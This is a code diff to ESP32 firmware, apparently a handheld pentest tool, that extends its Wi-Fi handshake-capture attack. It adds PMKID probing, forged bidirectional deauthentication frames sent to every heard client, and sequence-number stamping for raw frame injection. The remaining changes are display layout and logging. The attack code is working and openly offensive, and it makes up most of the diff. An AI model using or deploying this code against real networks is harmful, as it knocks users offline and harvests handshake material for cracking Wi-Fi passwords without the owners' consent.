@@ -17,6 +17,7 @@
 #include "evil_portal.h"
 #include "karma_attack.h"
 #include "sniffer.h"
+#include "wifi_toolkit/wt_pmkid.h"
 #include "vector"
 #include <Arduino.h>
 #include <globals.h>
@@ -115,7 +116,9 @@ void wifi_complete_cleanup(bool wait = true) {
     esp_wifi_set_promiscuous_rx_cb(NULL);
     esp_wifi_stop();
     WiFi.disconnect(true);
+#ifndef CONFIG_IDF_TARGET_ESP32P4
     WiFi.mode(WIFI_OFF);
+#endif
     if (wait) delay(300);
 }
 
@@ -135,9 +138,21 @@ void resetGlobalState() {
     tft.fillScreen(bruceConfig.bgColor);
 }
 
+static uint16_t s_rawFrameSeq = 0;
+
 void send_raw_frame(const uint8_t *frame_buffer, int size) {
+    uint8_t localBuf[256];
+    const bool stampSeq = (frame_buffer != nullptr && size >= 24 && size <= (int)sizeof(localBuf));
+    if (stampSeq) { memcpy(localBuf, frame_buffer, (size_t)size); }
     for (int i = 0; i < 3; i++) {
-        wifiRawTx(WIFI_IF_AP, frame_buffer, size);
+        if (stampSeq) {
+            uint16_t sc = (uint16_t)((s_rawFrameSeq++ & 0x0FFFU) << 4);
+            localBuf[22] = (uint8_t)(sc & 0xFF);
+            localBuf[23] = (uint8_t)(sc >> 8);
+            wifiRawTx(WIFI_IF_AP, localBuf, size);
+        } else {
+            wifiRawTx(WIFI_IF_AP, frame_buffer, size);
+        }
         vTaskDelay(pdMS_TO_TICKS(1));
     }
 }
@@ -168,11 +183,15 @@ void wsl_bypasser_send_raw_frame(const wifi_ap_record_t *ap_record, uint8_t chan
 void wifi_atk_info(const String &tssid, const String &mac, uint8_t channel) {
     drawMainBorder();
     tft.setTextColor(bruceConfig.priColor);
-    tft.drawCentreString("-=Information=-", tft.width() / 2, 28, SMOOTH_FONT);
-    tft.drawString("AP: " + tssid, 10, 48);
-    tft.drawString("Channel: " + String(channel), 10, 66);
-    tft.drawString(mac, 10, 84);
-    tft.drawString("Press " + String(BTN_ALIAS) + " to act", 10, tftHeight - 20);
+    int rowStep = LH * FP + 10;
+    int row1Y = BORDER_PAD_Y + FM * LH + 4;
+    tft.drawCentreString("-=Information=-", tft.width() / 2, BORDER_PAD_Y, SMOOTH_FONT);
+    tft.drawString("AP: " + tssid, BORDER_PAD_X, row1Y);
+    tft.drawString("Channel: " + String(channel), BORDER_PAD_X, row1Y + rowStep);
+    tft.drawString(mac, BORDER_PAD_X, row1Y + 2 * rowStep);
+    tft.drawString(
+        "Press " + String(BTN_ALIAS) + " to act", BORDER_PAD_X, tftHeight - BORDER_PAD_X - LH * FP
+    );
     vTaskDelay(200 / portTICK_PERIOD_MS);
     SelPress = false;
 
@@ -203,6 +222,7 @@ bool wifi_atk_setWifi() {
         }
         vTaskDelay(pdMS_TO_TICKS(100));
     }
+    wifiAllowFull24GHzBand();
 
     if (WiFi.softAPSSID() != bruceConfig.wifiAp.ssid && WiFi.softAPSSID() != WIFI_ATK_NAME) {
         uint8_t randomChannel = random(1, 12);
@@ -503,6 +523,7 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
         return;
     }
     vTaskDelay(pdMS_TO_TICKS(100));
+    wifiAllowFull24GHzBand();
     esp_wifi_set_storage(WIFI_STORAGE_RAM);
 
     if (!sniffer_prepare_storage(fs, !isLittleFS)) {
@@ -522,6 +543,7 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
     int initialNumEAPOL = num_EAPOL;
     int prevNumEAPOL = initialNumEAPOL;
     bool hasBeacons = false;
+    bool pmkidProbedOnBeacon = false;
     unsigned long autoDeauthTimer = millis();
     unsigned long countdownTick = 0;
 
@@ -532,6 +554,12 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
     char stopWord[8] = {0};
     size_t stopLen = 0;
 
+    auto sendPmkidProbe = [&]() {
+        uint8_t beaconBuf[512];
+        size_t beaconLen = sniffer_copy_target_beacon(beaconBuf, sizeof(beaconBuf));
+        wtSendPmkidProbe(bssid_array, tssid.c_str(), beaconLen ? beaconBuf : nullptr, beaconLen);
+    };
+
     auto sendDeauthBurst = [&]() {
         wsl_bypasser_send_raw_frame(&requested, channel, _default_target);
         for (int i = 0; i < 5; i++) {
@@ -539,6 +567,26 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
             vTaskDelay(10 / portTICK_PERIOD_MS);
         }
         deauthCount += 5;
+
+        // Bidirectional unicast deauth (AP -> STA and STA -> AP) for heard stations.
+        uint8_t stations[8][6];
+        size_t staCount = copyStationsForAp(captureKey, stations, 8);
+        for (size_t s = 0; s < staCount; ++s) {
+            memcpy(&deauth_frame[4], stations[s], 6);
+            memcpy(&deauth_frame[10], bssid_array, 6);
+            memcpy(&deauth_frame[16], bssid_array, 6);
+            send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
+            vTaskDelay(pdMS_TO_TICKS(5));
+
+            memcpy(&deauth_frame[4], bssid_array, 6);
+            memcpy(&deauth_frame[10], stations[s], 6);
+            memcpy(&deauth_frame[16], bssid_array, 6);
+            send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
+            vTaskDelay(pdMS_TO_TICKS(5));
+            deauthCount += 2;
+        }
+
+        if (hasBeacons && !hsTracker.msg1 && !hsTracker.pmkid) { sendPmkidProbe(); }
         needRedraw = true;
         autoDeauthTimer = millis();
     };
@@ -555,9 +603,14 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
         memcpy(targetBeacon.MAC, bssid_array, 6);
         targetBeacon.channel = channel;
         if (registeredBeacons.find(targetBeacon) != registeredBeacons.end()) { hasBeacons = true; }
+        if (hasBeacons && !pmkidProbedOnBeacon && !hsTracker.msg1 && !hsTracker.pmkid && phase != CAPTURED) {
+            pmkidProbedOnBeacon = true;
+            sendPmkidProbe();
+        }
 
         if (num_EAPOL > prevNumEAPOL) {
             prevNumEAPOL = num_EAPOL;
+            autoDeauthTimer = millis(); // protect in-progress M1->M2->M3 exchange
             needRedraw = true;
         }
 
@@ -571,6 +624,7 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
             }
         } else if (hsTracker.msg1 && phase == SCANNING) {
             phase = MONITORING;
+            autoDeauthTimer = millis();
         }
 
         // The command parser is busy for as long as this loop runs, so a stop
@@ -605,8 +659,8 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
             // "no devices to knock over" are the same silence from the other end
             // of the serial cable.
             uint8_t stations = stationCountForAp(captureKey);
-            Serial.printf("clients=%u eapol=%u msg1=%d\n", stations, num_EAPOL,
-                          hsTracker.msg1 ? 1 : 0);
+            Serial.printf("clients=%u eapol=%u msg1=%d pmkid=%d\n", stations, num_EAPOL,
+                          hsTracker.msg1 ? 1 : 0, hsTracker.pmkid ? 1 : 0);
         }
 
         if (needRedraw) {
@@ -656,6 +710,9 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
                     // above a red "MSG 4: None" on most successful captures.
                     tft.setTextColor(TFT_GREEN, bruceConfig.bgColor);
                     tft.println(" > Usable (M1-M3)");
+                } else if (hsTracker.pmkid) {
+                    tft.setTextColor(TFT_GREEN, bruceConfig.bgColor);
+                    tft.println(" > PMKID");
                 } else tft.println("");
             }
 
@@ -698,8 +755,9 @@ void capture_handshake(const String &tssid, const String &mac, uint8_t channel, 
     esp_wifi_set_promiscuous_rx_cb(NULL);
     esp_wifi_stop();
     delay(100);
-    Serial.printf("capture finished: msg1=%d msg2=%d msg3=%d msg4=%d deauths=%d\n",
-                  hsTracker.msg1, hsTracker.msg2, hsTracker.msg3, hsTracker.msg4, deauthCount);
+    Serial.printf("capture finished: msg1=%d msg2=%d msg3=%d msg4=%d pmkid=%d deauths=%d\n",
+                  hsTracker.msg1, hsTracker.msg2, hsTracker.msg3, hsTracker.msg4, hsTracker.pmkid,
+                  deauthCount);
     returnToMenu = true;
 }
 #endif
